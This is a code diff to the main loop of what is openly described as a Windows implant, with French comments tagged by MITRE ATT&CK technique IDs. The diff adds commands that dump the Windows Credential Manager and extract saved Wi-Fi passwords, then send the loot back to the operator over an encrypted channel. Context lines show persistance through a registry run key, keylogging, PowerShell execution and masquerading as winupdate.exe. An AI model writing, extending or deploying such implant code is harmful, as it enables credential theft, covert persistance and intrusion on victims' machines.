@@ -34,6 +34,8 @@
  *   persist_install      — installe la persistance Registry Run Key (T1547.001)
  *   persist_remove       — supprime la persistance
  *   persist_status       — vérifie si la persistance est active
+ *   loot_creds           — dump du Windows Credential Manager (T1555.004)
+ *   loot_wifi            — extraction mots de passe Wi-Fi (T1552)
  *   exit                 — arrêt propre de l'implant
  *
  * Modes de compilation :
@@ -57,8 +59,9 @@
  *   T1573.001 — Encrypted Channel (mTLS)
  *   T1056.001 — Input Capture: Keylogging
  *   T1547.001 — Boot or Logon Autostart Execution: Registry Run Keys
- *   T1036.003 — Masquerading:
- * Rename System Utilities (winupdate.exe)
+ *   T1036.003 — Masquerading: Rename System Utilities (winupdate.exe)
+ *   T1555.004 — Credentials from Password Stores: Windows Credential Manager
+ *   T1552     — Unsecured Credentials (Wi-Fi saved passwords)
  */
 
 #ifdef _WIN32
@@ -67,6 +70,7 @@
 #include <unistd.h> /* sleep (pour tests sur Linux) */
 #endif
 
+#include "../payloads/loot.h"
 #include "../payloads/masquerade.h"
 #include "../payloads/screenshot.h"
 #include "../payloads/shell.h"
@@ -543,6 +547,52 @@ int main(void) {
             /* ps <commande> — exécution PowerShell (T1059.001) */
             if (strncmp(cmd, "ps ", 3) == 0) {
                 int out_len = exec_ps(cmd + 3, buf, BUFFER_SIZE - 4);
+                buf[out_len] = '\x00';
+                buf[out_len + 1] = 'E';
+                buf[out_len + 2] = 'N';
+                buf[out_len + 3] = 'D';
+                tls_send(c, buf, out_len + 4);
+                continue;
+            }
+
+            /* loot_creds — dump du Windows Credential Manager (T1555.004) */
+            if (strcmp(cmd, "loot_creds") == 0) {
+                char *out = loot_credentials();
+                int out_len;
+
+                if (out != NULL) {
+                    out_len = (int)strlen(out);
+                    if (out_len > BUFFER_SIZE - 5)
+                        out_len = BUFFER_SIZE - 5;
+                    memcpy(buf, out, out_len);
+                    free(out);
+                } else {
+                    out_len = snprintf(buf, BUFFER_SIZE - 4,
+                                       "[loot] error — out of memory\r\n");
+                }
+                buf[out_len] = '\x00';
+                buf[out_len + 1] = 'E';
+                buf[out_len + 2] = 'N';
+                buf[out_len + 3] = 'D';
+                tls_send(c, buf, out_len + 4);
+                continue;
+            }
+
+            /* loot_wifi — extraction mots de passe Wi-Fi (T1552) */
+            if (strcmp(cmd, "loot_wifi") == 0) {
+                char *out = loot_wifi();
+                int out_len;
+
+                if (out != NULL) {
+                    out_len = (int)strlen(out);
+                    if (out_len > BUFFER_SIZE - 5)
+                        out_len = BUFFER_SIZE - 5;
+                    memcpy(buf, out, out_len);
+                    free(out);
+                } else {
+                    out_len = snprintf(buf, BUFFER_SIZE - 4,
+                                       "[loot] error — out of memory\r\n");
+                }
                 buf[out_len] = '\x00';
                 buf[out_len + 1] = 'E';
                 buf[out_len + 2] = 'N';
